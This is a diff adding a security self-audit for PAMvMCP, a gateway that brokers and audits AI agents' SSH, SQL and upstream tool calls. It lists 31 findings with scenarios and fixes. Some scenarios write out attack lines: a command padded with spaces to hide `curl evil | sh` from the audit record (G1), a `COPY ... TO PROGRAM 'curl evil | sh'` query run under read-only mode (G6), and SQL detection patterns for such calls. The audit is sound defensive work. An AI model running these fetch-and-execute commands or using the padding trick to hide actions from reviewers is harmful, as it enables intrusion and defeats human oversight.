@@ -1,0 +1,330 @@
+# PAMvMCP — Security gaps (self-audit)
+
+> 🟢 **Living document** — a finding is added when it is found and marked closed in the same
+> change that closes it (see the [docs hub](README.md)).
+>
+> Last updated: 2026-10-19 · Reflects: Phases 0–12 (v0.1.10). **Audit of 2026-10-19:** two
+> independent read-only reviews (the agent-facing path; persistence, HA, operations and the
+> administration surface) plus tooling (`govulncheck`, `gosec` at every confidence,
+> per-function coverage). Every finding below was verified against the code before it was
+> recorded. **None has been fixed yet**; this document is the backlog the next phases work from.
+
+## How to read this
+
+- **Severity** is about consequence in a real deployment, not exploit difficulty. *High* means
+  the system does something materially different from what its documentation promises, or a
+  deployment following the shipped manifests misbehaves. *Medium* is a defect a careful operator
+  would want closed before trusting the system. *Low* is correctness or hygiene. *Hardening* is
+  a weak default or a missing belt.
+- **Status** is `open` or `closed (Phase N)`.
+- Items the [threat model](AGENT-THREAT-MODEL.md) already lists as known boundaries are not
+  repeated here.
+
+## Summary of the 2026-10-19 audit
+
+| Severity | Count | Theme |
+|---|---|---|
+| Critical | 0 | — |
+| High | 6 | audit fidelity of the chain; per-replica state that contradicts the HA claim; unthrottled authentication; database side effects under read-only |
+| Medium | 12 | fail-closed gaps around approvals, result bounding, capacity exhaustion, lifecycle, operations |
+| Low | 13 | correctness and hygiene |
+| Hardening | 15 | defaults, CI supply chain, deployment manifests, coverage |
+
+Verified sound (not findings): grant enforcement in every tool; exact-match target and policy
+names; native argument validation; resume tokens (subject-bound, hashed, one conditional
+UPDATE); the decision claim; four-eyes including administrators; re-validation fail-closed;
+session ids random and bound to the identity; chain canonical form unambiguous and appends
+advisory-locked; `Field` quoting on every untrusted detail; multi-statement SQL refused;
+upstream transport (TLS 1.2+, no redirects, body cap, no header injection); capability
+backstop; implicit deny; console escaping on every sink; CSP; config strictness; container
+hardening; both stores against the conformance suite.
+
+---
+
+## High
+
+### G1. The chain records only a prefix of each argument and a 64-bit result digest — open
+
+`broker.chainEvent` renders each argument through `Field(v, 160)` and the result digest as the
+first 8 bytes of SHA-256; the primary trail carries no arguments at all; the parked-call row,
+which holds full arguments, is deleted on decision. `PAM_MAX_ARG_BYTES` admits 16 KiB.
+
+*Scenario:* an agent with a broad `allow` sends `command: "uptime <150 spaces> ; curl evil | sh"`.
+Policy sees the whole string (no authorization bypass), but the HMAC-covered row a reviewer
+reads under Phase 11 shows the benign prefix and the full text exists nowhere afterwards. Same
+for `sql` and upstream arguments.
+
+*Fix:* add `args_sha256:` over the canonical argument JSON (already computed for the cap) to the
+chained detail and keep the full 32-byte result digest; persist full arguments in a side table
+keyed by that hash, or raise the per-value bound to the arg cap.
+
+### G2. Deleting an upstream target leaves its tools registered; recreating the name rebinds them to the old target — open
+
+`deleteTarget` never unregisters `<target>__*`; `upstreamTool` holds a value copy of the
+target; `Execute` checks the grant by *name* but dials the stale struct (old id, old URL).
+
+*Scenario:* delete `vendor-mcp` (URL A), later create `vendor-mcp` (URL B) and grant an agent.
+Until a restart `tools/list` still advertises the old pins, and a call passes the grant check
+against the new row while the request goes, with no credential (the old id has none), to URL A.
+
+*Fix:* unregister by prefix in `deleteTarget`; make `Execute` use the target `grantedTarget`
+returned and require its id to equal the pinned one. G3's read-through design removes the class.
+
+### G3. The upstream tool registry is per process: re-pin, drift and delete do not propagate across replicas — open
+
+`registerUpstreamTools` mutates one replica's registry; `loadUpstreamTools` runs once at
+startup; drift unregisters locally. `deploy/k8s` runs two replicas.
+
+*Scenario:* an administrator re-pins on pod A after a legitimate upstream change. Pod B still
+holds the old hash; every call landing on B sees the new, approved schema, mismatches the old
+pin, audits a false `upstream.tools_drifted`, alerts, and unregisters the tool on B until a
+rollout restart. A target pinned on A is unknown to B.
+
+*Fix:* read pins through the store (compare the live hash against the stored row, rebuild the
+per-target tools when `max(pinned_at)` changes) rather than trusting the in-memory copy.
+
+### G4. MCP sessions live in one replica's memory and the Kubernetes Service has no affinity — open
+
+`mcp.Sessions` is a map; a request naming a session another process minted is 404
+("initialize again"); `deploy/k8s/service.yaml` sets no `sessionAffinity`; the README says
+"scale freely". Behind two replicas an agent flaps 404 on roughly half its requests and each
+forced re-initialize starts a new run, fragmenting the Phase 11 view.
+
+*Fix (minimal):* `sessionAffinity: ClientIP` on `pamvmcp-mcp`. *Proper:* a self-authenticating
+session id (HMAC of subject + random under the custody key) or sessions in the store.
+
+### G5. Failed authentication is not throttled on either surface — open
+
+`PAM_AGENT_RATE_PER_MIN` applies after a successful bearer verification and only inside
+`tools/call`; nothing limits failed bearers on `/mcp` or failed keys on `/api/*`. Agent keys
+and user tokens are 256-bit random (online guessing is infeasible), but the bootstrap
+`PAM_API_KEY` is operator-chosen with a 16-character floor, and unthrottled failures are also a
+cheap way to load the store (`GetAgentKeyByTokenHash` per attempt).
+
+*Fix:* a per-source-IP fixed window on failed authentications for both `authz` and `agentAuth`
+(PAMv1's `PAM_AUTH_RATE_PER_MIN`), with `PAM_TRUSTED_PROXY_HOPS` for the client address.
+
+### G6. `db_query` read-only mode does not stop server-side side effects; no SQL tripwires ship; least privilege is not required — open
+
+`READ ONLY` prevents writes to tables. It does not block `COPY (…) TO PROGRAM` (command
+execution on the database host for a role with `pg_execute_server_program` or superuser),
+`pg_read_file`, `pg_ls_dir`, `dblink_exec`, `pg_terminate_backend`, `pg_reload_conf`, `NOTIFY`
+or `SET ROLE`. The shipped deny list holds shell patterns only, while `db_query` presents it as
+the SQL guard; no document says the vaulted role must not be superuser.
+
+*Scenario:* an agent allowed `mode: read_only` on a target whose vaulted role is superuser runs
+`COPY (SELECT 1) TO PROGRAM 'curl evil | sh'` — executed, audited as a read.
+
+*Fix:* require and document a least-privilege role (no superuser, no
+`pg_read_server_files` / `pg_execute_server_program` / `pg_signal_backend`); ship SQL tripwires
+(`\bCOPY\b.*\bPROGRAM\b`, `\bpg_read_file\b`, `\bpg_ls_dir\b`, `\bdblink`,
+`\bpg_terminate_backend\b`, `\blo_(im|ex)port\b`); `SET LOCAL statement_timeout` and a fixed
+`search_path` before the statement.
+
+---
+
+## Medium
+
+### G7. The approval decision row is best-effort; an approved execution can appear in the chain without its approver — open
+
+`chainApproval` logs on failure and `Decide` proceeds to `execute`, whose `tool_call.requested`
+append is fail-closed but names the agent as actor. `WithApproved(ctx, approver)` is set and
+`ApprovedBy` has no callers. A transient chain failure on the granted append yields a chain
+showing a `require_approval` call executing with no human decision row.
+
+*Fix:* make the granted/denied append fail-closed (the parked row is already claimed, so
+refusing is safe) and put `approver:` into the `tool_call.requested` detail.
+
+### G8. The result byte cap is ineffective for array-shaped data; `dbexec` bounds rows, not bytes; results are retained in a cache nothing reads — open
+
+`capResult` shortens only top-level string fields and otherwise returns the oversized data with
+`truncated: true`; `db_query` rows (`[][]any`) and upstream `content` are never shortened;
+`dbexec` stops at `MaxRows` with no byte accounting (its own comment claims otherwise); `finish`
+stores results in `b.calls`, which no route reads. `SELECT repeat('x', 5e7) FROM
+generate_series(1,500)` under a read-only allow pulls 25 GB-shaped data into the broker and past
+the 64 KiB cap.
+
+*Fix:* count encoded bytes in the `dbexec` loop and stop at a `MaxBytes`; make `capResult` fail
+closed for non-string overflow (drop `rows`/`content`, keep metadata); stop caching results.
+
+### G9. One agent can exhaust shared capacity — open
+
+`maxParked` (1024) is deployment-wide; `HandleBatch` has no item cap (a 1 MiB body is ~15k
+`tools/call` items, each a policy evaluation and two inserts under one advisory lock);
+`PAM_AGENT_RATE_PER_MIN` and `PAM_AGENT_BUDGET_PER_DAY` default to off; `volumeRefusal` runs
+only inside `tools/call`; every authenticated request writes `last_used_at`.
+
+*Fix:* a per-subject parked cap beside the global one; cap batch items (e.g. 32) and count each
+against the limiter; a non-zero default rate; throttle `TouchAgentKey` to once a minute.
+
+### G10. `broker/resume` misreports during and after a decision — open
+
+Between the claim (`DeleteParkedCall`) and `PutCallOutcome`, a live token finds neither row and
+is reported as "invalid, expired or already-used", so a polling agent stops polling during a
+long execution and the sealed output is never collected. A decision at T+14:59 of a 15-minute
+window stores the outcome with the same expiry as the token: one second to collect.
+
+*Fix:* when the peek succeeds but nothing is stored yet, answer `pending_approval`; give the
+stored outcome and the token a grace window measured from the decision.
+
+### G11. Deleting a user orphans the agents they own; delete audit rows carry only ids — open
+
+`deleteUser` never checks `agent_keys.owner`; the invariant "an agent names an existing human
+owner" holds only at creation. `user.delete` and `grant.delete` audit `id:N` only.
+
+*Fix:* refuse (409) while the user owns active agents, or suspend them in the same change and
+audit `reason:owner-offboarded`; fetch before delete and record `user:`, `role:`, `target:`,
+`agent:`.
+
+### G12. The username namespace collides with the bootstrap principal and with role names used in `approvers:` — open
+
+The bootstrap principal is `admin`; `createUser` accepts `admin`, `approver`, `auditor`;
+`ApproverGroups()` is name + role + groups. A user named `admin` makes every `actor:admin` audit
+row ambiguous and satisfies `approvers: [admin]` in the shipped policies by *name*.
+
+*Fix:* reject usernames equal to the bootstrap name or any role name; render the bootstrap
+principal as something the username regex cannot spell (`bootstrap:admin`).
+
+### G13. `GET /api/audit/chain` is unclamped and `verify` loads the whole chain — open
+
+`listChain` passes `limit` straight through (0 = all); `auditchain.Verify` calls
+`ListChain(ctx, 0)`. On a large chain an auditor pulls the table into one replica, and under
+the compose `statement_timeout=30s` verification starts failing as "chain unreadable".
+
+*Fix:* clamp `listChain`, add a cursor, and verify in id-ordered pages.
+
+### G14. Health checks break the moment native TLS is enabled; `/readyz` never touches the store — open
+
+`-healthcheck` dials `https://127.0.0.1:…` with a default client (the certificate must carry a
+loopback SAN); the Kubernetes probes use `httpGet` without `scheme: HTTPS`; `/readyz` is the
+`/healthz` handler, so a replica with a dead pool stays Ready.
+
+*Fix:* a loopback health listener or `ServerName`/skip-verify on loopback only; document
+`scheme: HTTPS`; ping the store in `readyz`.
+
+### G15. A failed `loadUpstreamTools` at startup is logged, not fatal — open
+
+A transient store error leaves the replica serving zero upstream tools until someone notices:
+silent narrowing, against the fail-loud rule. *Fix:* return the error from `api.New`.
+
+### G16. The per-agent rate limit is per replica — open
+
+With N replicas the effective limit is N× `PAM_AGENT_RATE_PER_MIN`; the budget is chain-backed
+and correct. *Fix:* document, or count the last minute from the chain like the budget.
+
+### G17. Request-context cancellation records `failed` for side effects that ran — open
+
+`Execute` runs on the agent's (or approver's) HTTP context; `sshexec` closes the session on
+cancellation and returns an error although the remote command may have completed or continues.
+The chain row exists (invariant 5 holds) but reads `failed: context canceled`.
+
+*Fix:* run `Execute` under `context.WithoutCancel` plus the tool timeout so the real exit
+status is what gets chained.
+
+### G18. CI does not prove the HA claim on PostgreSQL, never boots the image, and the manifests pin a stale image — open
+
+`TestApprovalAcrossReplicas` runs on memstore only; the image job runs `-version`; no
+upgrade-path (older `schema_migrations`) test; `deploy/k8s/deployment.yaml` pins `v0.1.7`,
+which lacks migrations 0004–0005 and `db_query`.
+
+*Fix:* gate the HA test on `PAM_TEST_DATABASE_URL` like the contract suite; boot the image with
+the memory store and hit `/healthz`; bump the tag with each release.
+
+---
+
+## Low
+
+### G19. Session eviction across agents — open
+`initialize` opens a session before any dispatch with no limit; at 4096 the globally stalest is
+evicted, so one agent looping `initialize` evicts everyone else's sessions and fragments their
+runs. *Fix:* per-subject session cap; evict within the caller's own set first.
+
+### G20. The raw JSON Schema gate accepts what it does not understand — open
+`additionalProperties` given as a sub-schema is treated as `true`; `items`, combinators, `$ref`,
+`pattern`, bounds are ignored; `{"type":"object"}` admits any argument set that policy can only
+see if a rule names the key. *Fix:* validate undeclared keys against the sub-schema and `items`;
+refuse to pin unsupported combinators, or document the `present`-gating requirement.
+
+### G21. Upstream error text and content pass through unredacted — open
+An upstream that echoes its request leaks the injected bearer to the agent (and the chain).
+`dbexec` has a `redact` precedent; the gateway has none. *Fix:* scrub the decrypted header
+values from upstream errors and text content.
+
+### G22. `GET /api/approvals` shows every pending call's arguments to every approver — open
+An approver outside a rule's groups reads commands they cannot decide. *Fix:* filter by
+`approverPermitted`.
+
+### G23. `Withdraw` is unreachable from the agent surface — open
+No `broker/withdraw` method; `tool_call.withdrawn` can never be written. *Fix:* wire it or drop it.
+
+### G24. `resume_tokens` is never pruned — open
+The only table with an expiry and no sweeper. *Fix:* delete expired rows in `SweepExpiredParked`.
+
+### G25. Store divergences the suite does not catch — open
+`memstore.ListPins` returns `nil` (renders `null`) where pgstore returns `[]`; `Pending` differs
+when a decided event precedes a pending one in the same session (latent — the broker cannot
+produce it today); chain `ts` is transaction start, taken before the advisory lock, so `ts` can
+disorder against `id` under contention (`clock_timestamp()` or set after the lock).
+
+### G26. The console cannot create `postgres` targets or their credentials — open
+The kind selector offers `ssh`/`mcp`, no `database` field, and the credential screen offers
+`bearer`/`header` for a non-ssh target. REST works.
+
+### G27. Policy and deny list are loaded once — open
+A ConfigMap edit is inert until a rollout; what is on disk and what is enforced diverge
+silently. *Fix:* document "edit → `kubectl rollout restart`", or detect the change and refuse.
+
+### G28. `expires_in_days` overflows `time.Duration` — open
+Values ≥ 106752 produce garbage expiries. *Fix:* cap (e.g. ≤ 3650).
+
+### G29. Store error text reaches clients on 500s — open
+Several handlers append `err.Error()` for non-sentinel store errors. *Fix:* log it, return a
+fixed message.
+
+### G30. The alert webhook is unauthenticated and unbounded — open
+No signature or shared secret for the receiver to verify origin; one goroutine per event with no
+bound. *Fix:* HMAC signature header; a bounded worker with a dropped-events counter.
+
+### G31. No rotation path for any long-lived secret — open
+Agent keys and user tokens rotate only by delete + recreate (which drops grants); the bootstrap
+key is a permanent superuser; the chain signer seed is custody-only with no rotation or overlap
+window; a `PAM_MASTER_KEY` rotation has no re-wrap tool for `credentials` and `key_material`.
+
+---
+
+## Hardening
+
+- **Control-plane database TLS is silent.** Any `postgres://` URL is accepted; compose uses
+  `sslmode=disable`; pgx defaults to `prefer` (silent plaintext fallback). Warn when the store
+  URL's sslmode is absent, `disable` or `prefer`.
+- **`PAM_DB_SSLMODE=require` does not verify the target's certificate.** `verify-full` is the
+  safer default for a credential-injecting leg.
+- **`InsecureIgnoreHostKey` without `PAM_SSH_KNOWN_HOSTS`** hands a password to a
+  machine-in-the-middle. Logged; consider refusing password credentials without a pin.
+- **Rate and budget default to off.** A non-zero default rate costs nothing honest.
+- **Non-transactional credential create.** A crash between insert and seal leaves a row with an
+  empty secret that `pickCredential` can select (decrypt then fails loudly).
+- **Denied/failed outcomes are chained best-effort.** Only executions are fail-closed.
+- **`renderScope` splices raw argument values** into the HMAC-covered `scope` column; no field
+  forgery, but control characters reach viewers.
+- **`initialize` inside a batch on a live session** overwrites client provenance mid-run.
+- **Policy cannot address nested arguments** (`args.a.b` is a literal key), so upstream tools
+  with nested inputs can only be matched on the whole object.
+- **`custody` compares the explicit HMAC key with `!=`** (startup-only, operator-supplied).
+- **CI supply chain:** linters installed `@latest`; kustomize via `curl … | bash` from `master`.
+- **NetworkPolicy egress** allows only 22/443 to `10.0.0.0/8` (no 5432 for `db_query`) and the
+  database rule matches only an in-namespace `app: postgres` pod, contrary to the README's
+  managed-instance guidance. No PodDisruptionBudget or topology spread for two replicas.
+- **`govulncheck`:** `GO-2026-5932` (`golang.org/x/crypto/openpgp` unmaintained) is in a
+  required module and not imported by this code — informational.
+- **`gosec` at low confidence:** two `G101` hits on constant names (`targetCols`, the capability
+  name map) — false positives.
+- **Coverage without a database:** `dbexec` and `pgstore` are 0% (CI's Postgres job covers
+  them); `cmd/pamvmcp` is 0% (`custody` has no test); in `api`, `getTarget`, `deleteCredential`,
+  `listGrants`, `deleteGrant`, `deleteAgent`, `listUsers` and `MCPHandler` have no test.
+
+## Change log
+
+| Date | Change |
+| --- | --- |
+| 2026-10-19 | First audit (Phases 0–12, v0.1.10): 6 High, 12 Medium, 13 Low, 15 Hardening, all open. |
